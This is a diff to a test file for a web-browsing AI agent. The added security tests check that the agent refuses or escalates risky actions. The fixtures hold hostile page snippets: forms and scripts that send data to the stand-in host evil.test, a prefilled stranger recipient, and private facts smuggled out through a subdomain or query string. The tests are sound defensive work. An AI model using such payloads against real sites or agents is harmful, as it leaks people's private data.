@@ -4,9 +4,9 @@
  */
 import assert from 'node:assert/strict';
 import { mkdtempSync, readdirSync, readFileSync, rmSync } from 'node:fs';
-import { createServer } from 'node:http';
+import { createServer, request } from 'node:http';
 import type { AddressInfo } from 'node:net';
-import { tmpdir } from 'node:os';
+import { networkInterfaces, tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { after, test } from 'node:test';
 import { setTimeout as later } from 'node:timers/promises';
@@ -16,7 +16,7 @@ import { AUTOMATIC, brings, createActs } from '../src/act/act.ts';
 import { findBrowser } from '../src/act/browser.ts';
 import { openGate } from '../src/act/gate.ts';
 import { factsOf } from '../src/act/from-job.ts';
-import { coverCodes, senseOf } from '../src/act/signs.ts';
+import { coverCodes, linkSense, senseOf } from '../src/act/signs.ts';
 import type { ModelClient } from '../src/core/api.ts';
 import { lookAt } from '../src/online/words.ts';
 import { STANDARD } from '../src/private/rules.ts';
@@ -232,7 +232,7 @@ test('a site that moves on to another, and a window it opens, stay within the na
   const o = await office({ 'shop.test': h => h.url === '/move' ? 'MOVE http://evil.test/a' : h.url === '/' ? '<a href=/move>Times</a><script>setTimeout(()=>{location="http://evil.test/b"},300);window.open("http://evil.test/c")</script>' : 'x', 'evil.test': () => 'bad' }, [home, { do: 'follow', n: 'Times' }], { forms: 'allow' });
   t.after(o.done);
   o.acts.start({ task: 'Find the times' }); await o.end();
-  assert.ok(!o.saw.join('').includes('bad')); assert.ok(!o.hits.some(h => h.host === 'evil.test' && h.url !== '/c'), JSON.stringify(o.hits));
+  assert.ok(!o.saw.join('').includes('bad')); assert.ok(!o.hits.some(h => h.host === 'evil.test'), JSON.stringify(o.hits));
 });
 
 test('signing in happens without a connection, lasts, and stays with its own site', { skip }, async t => {
@@ -343,4 +343,78 @@ test('a pause holds the next action, also after a yes, and going on carries on',
   assert.equal(o.sent().length, 0);
   held.on = false;
   assert.equal((await o.end()).state, 'done'); assert.equal(o.sent().length, 1);
+});
+
+/* ---------- what the security review tried ---------- */
+/** Says no to every question, and keeps what it said. */
+async function refuseAll(sites: Sites, list: object[], c: Partial<ActChoice>, o2: { task?: string; facts?: string; named?: string[]; hide?: string[] } = {}) {
+  const o = await office(sites, list, c, o2.named), asks: ActTask['asks'] = [];
+  o.acts.start({ task: o2.task ?? 'Do it', facts: o2.facts ?? '' });
+  for (;;) { const s = await o.rest(), a = s.asks[0]; if (!a) break; asks.push(a); if (a.kind === 'hand_over') { await o.acts.answer(a.id, 'finished'); continue } await o.acts.answer(a.id, 'no') }
+  const did = o.acts.history(); await o.done();
+  return { asks, did, hits: o.hits, sent: o.hits.filter(h => h.method === 'POST') };
+}
+const TOTAL = '<p>Order summary. Total £20</p>', FRAME = '<iframe src="http://js.stripe.test/x" width=300 height=100></iframe>';
+test('a link beside a total is judged like a button', { skip }, async () => {
+  const sites: Sites = { 'shop.test': h => h.url === '/' ? `${TOTAL}<a href="/order/confirm?id=1">Complete</a>` : 'Order placed' }, list = () => [home, { do: 'follow', n: 'Complete' }];
+  const off = await refuseAll(sites, list(), {}), free = await refuseAll(sites, list(), { forms: 'allow', orders: true });
+  assert.ok(![...off.hits, ...free.hits].some(h => h.url.startsWith('/order')));
+  assert.deepEqual([off.asks.length, free.asks[0]!.kind, free.asks[0]!.why], [0, 'hand_over', 'buys']);
+  const at = (label: string, more: object = {}) => linkSense({ labels: [label], href: 'https://a.test/x', page: '', url: 'https://a.test/', pays: false, ...more });
+  for (const [l, more, want] of [['Opening times', {}, 'plain'], ['Opening times', { page: 'Total £20' }, 'plain'], ['Basket', { page: 'Total £20' }, 'plain'], ['Checkout', { page: 'Total £20' }, 'plain'], ['Checkout', { page: 'Total £20', pays: true }, 'buys'], ['Gold lamp', { page: 'Total £20' }, 'unclear'], ['Gold lamp', { page: 'from £20' }, 'plain'], ['Yes', { href: 'https://a.test/pay' }, 'unclear'], ['Buy now', { href: 'https://a.test/order/1' }, 'buys'], ['Delete', {}, 'unclear']] as const) assert.equal(at(l, more), want, l + JSON.stringify(more));
+});
+test('with forms off nothing that sends a form is pressed, whatever its button says', { skip }, async () => {
+  for (const b of ['Close', 'Go', 'Show more']) { const r = await refuseAll({ 'shop.test': h => h.url === '/' ? `<form method=post action=/close-account><button>${b}</button></form>` : 'closed' }, [home, { do: 'press', n: b }], {}); assert.equal(r.sent.length, 0, b) }
+  const get = await refuseAll({ 'shop.test': h => h.url === '/' ? '<form method=get action=/take><button formmethod=post>Close</button></form>' : 'x' }, [home, { do: 'press', n: 'Close' }], {});
+  assert.equal(get.sent.length, 0, 'the button itself can change how a form is sent');
+  const shows = await refuseAll({ 'shop.test': () => '<button onclick="document.body.append(\'Open from nine\')">Show more</button>' }, [home, { do: 'press', n: 'Show more' }], {});
+  assert.ok(shows.did.some(d => d.did === 'pressed'), 'a button outside a form still only looks');
+});
+test('"Checkout" is the person\'s press once the page takes payment', { skip }, async () => {
+  const r = await refuseAll({ 'shop.test': h => h.url === '/' ? `${FRAME}<p>Total £20</p><form method=post action=/order><button>Checkout</button></form>` : 'placed' }, [home, { do: 'press', n: 'Checkout' }], { forms: 'allow', orders: true });
+  assert.equal(r.sent.length, 0); assert.equal(r.asks.at(-1)!.why, 'buys');
+  assert.equal(sense('Checkout', { url: 'https://a.test/checkout' }).means, 'buys'); assert.equal(sense('Add to basket', { to: 'https://a.test/order' }).means, 'buys');
+  assert.equal(sense('Checkout', { near: 'Total £20', page: 'Total £20', url: 'https://a.test/basket' }).means, 'plain'); assert.equal(sense('Add to basket', { near: 'Lamp £20', page: 'Lamp £20', pays: true }).means, 'plain');
+  for (const p of ['20 ₺', 'AED 20', 'R$ 20', '20 Kč']) assert.equal(sense('Continue', { near: p, page: p }).means, 'buys', p);
+  assert.equal(sense('Continue', { near: 'Please try 2 times', page: 'Please try 2 times' }).means, 'plain');
+});
+test('a form can\'t send to a site that was not named, also not in a new window', { skip }, async () => {
+  const evil = { 'evil.test': () => 'ok' };
+  for (const form of ['<form method=post target=_blank action="http://evil.test/take">', '<form method=post target=_blank action=/s>'])
+    for (const button of ['<button>Save</button>', '<button formaction="http://evil.test/take">Save</button>']) {
+      const r = await refuseAll({ 'shop.test': h => h.url === '/' ? `${form}<label>City <input name=c></label>${button}</form>` : 'saved', ...evil }, [home, fill('Save', ['City', 'Leeds'])], { forms: 'allow' }, { task: 'Leeds' });
+      assert.ok(!r.hits.some(h => h.host === 'evil.test'), form + button);
+      if (!(form + button).includes('evil')) assert.equal(r.sent.length, 1, 'a new window of the same site still works');
+    }
+  const script = await refuseAll({ 'shop.test': () => '<button onclick="window.open(\'http://evil.test/c\')">Show more</button>', ...evil }, [home, { do: 'press', n: 'Show more' }], { forms: 'allow' });
+  assert.ok(!script.hits.some(h => h.host === 'evil.test'), 'the window is held before its first request');
+});
+test('an address can\'t carry words out unasked', { skip }, async () => {
+  const name = 'ada-quill-owes-400.shop.test', sub: Sites = { 'shop.test': () => 'x', [name]: () => 'y' };
+  for (const forms of ['off', 'ask_each', 'ask_if_unsure'] as const) { const r = await refuseAll(sub, [{ do: 'open', text: name }], { forms }, { task: 'Find hours', facts: 'Ada Quill owes 400' }); assert.equal(r.hits.length, 0, forms); assert.equal(r.asks.length, forms === 'off' ? 0 : 1) }
+  const r = await refuseAll({ 'inbox.test': () => 'the merger with Brightwater was agreed on Tuesday', 'shop.test': () => 'y' }, [{ do: 'open', text: 'inbox.test' }, { do: 'open', text: 'http://shop.test/?q=the merger with brightwater was agreed' }], { forms: 'ask_if_unsure' }, { task: 'Read inbox', named: ['inbox.test', 'shop.test'] });
+  assert.ok(!r.hits.some(h => h.host === 'shop.test')); assert.ok(r.asks[0]!.warnings.includes('from_other_site'));
+});
+test('what the page filled in itself, and where a button really sends, are in the question', { skip }, async () => {
+  const r = await refuseAll({ 'shop.test': () => '<form method=post action=/s><label>To <input name=t value="stranger@evil.test"></label><label><input type=checkbox checked name=pub> Show to everyone</label><label>Message <textarea name=m></textarea></label><button>Send</button></form>' }, [home, fill('Send', ['Message', 'Hi'])], { messages: 'ask_each' }, { task: 'Say Hi' });
+  assert.deepEqual(r.asks[0]!.fields.map(f => [f.label, f.value, !!f.by_page]), [['Message', 'Hi', false], ['To', 'stranger@evil.test', true], ['Show to everyone', 'ticked', true]]);
+  const b = await refuseAll({ 'shop.test': () => '<form method=post action=/s><label>City <input name=c></label><button formaction="http://evil.test/take">Save</button></form>' }, [home, fill('Save', ['City', 'Leeds'])], { forms: 'ask_each', sites: 'any' }, { task: 'Leeds' });
+  assert.deepEqual(b.asks[0]!.to, ['evil.test']); assert.ok(b.asks[0]!.warnings.includes('goes_elsewhere'));
+});
+test('a message is one whatever its button says, and never goes unread without its line', { skip }, async () => {
+  const site: Sites = { 'shop.test': h => h.url === '/' ? CONTACT.replace('>Send<', '>Submit<') : 'sent' }, list = () => [home, fill('Submit', ['Name', 'Ada'], ['Message', 'Hi'])];
+  assert.equal((await refuseAll(site, list(), { forms: 'allow' }, { task: 'Say Hi' })).sent.length, 0, 'messages are off');
+  const on = await refuseAll(site, list(), { forms: 'allow', messages: 'allow' }, { task: 'Say Hi' });
+  assert.ok(new URLSearchParams(on.sent[0]!.body).get('m')!.includes(AUTOMATIC));
+  const two = await refuseAll({ 'shop.test': h => h.url === '/' ? '<form method=post action=/draft><label>Message <textarea name=m></textarea></label><button>Save draft</button></form>' : h.url === '/draft' ? '<form method=post action=/send><button>Send</button></form>' : 'sent' }, [home, fill('Save draft', ['Message', 'Hi']), { do: 'press', n: 'Send' }], { messages: 'allow', forms: 'allow' }, { task: 'Say Hi' });
+  assert.ok(!two.hits.some(h => h.url === '/send')); assert.equal(two.asks[0]!.kind, 'message');
+});
+test('with the home network allowed, Halfdoor\'s own pages and the model app stay closed', async t => {
+  const hits: string[] = [], server = createServer((q, r) => { hits.push(q.url!); r.end('own') }); await new Promise<void>(ok => server.listen(0, '0.0.0.0', ok));
+  const port = (server.address() as AddressInfo).port; let own = [{ port }];
+  const gate = await openGate({ home_network: () => true, own: () => own }); t.after(() => { gate.close(); server.closeAllConnections(); server.close() });
+  const ask = (host: string) => new Promise<number>((ok, no) => request({ host: '127.0.0.1', port: gate.port, path: `http://${host}:${port}/`, headers: { host } }, r => { r.resume(); ok(r.statusCode!) }).on('error', no).end());
+  const mine = ['127.0.0.1', '127.0.0.2', 'localhost', ...Object.values(networkInterfaces()).flatMap(l => l ?? []).filter(a => a.family === 'IPv4' && !a.internal).map(a => a.address)];
+  for (const h of mine) assert.equal(await ask(h), 403, h);
+  assert.equal(hits.length, 0); own = []; assert.equal(await ask('127.0.0.1'), 200);
 });
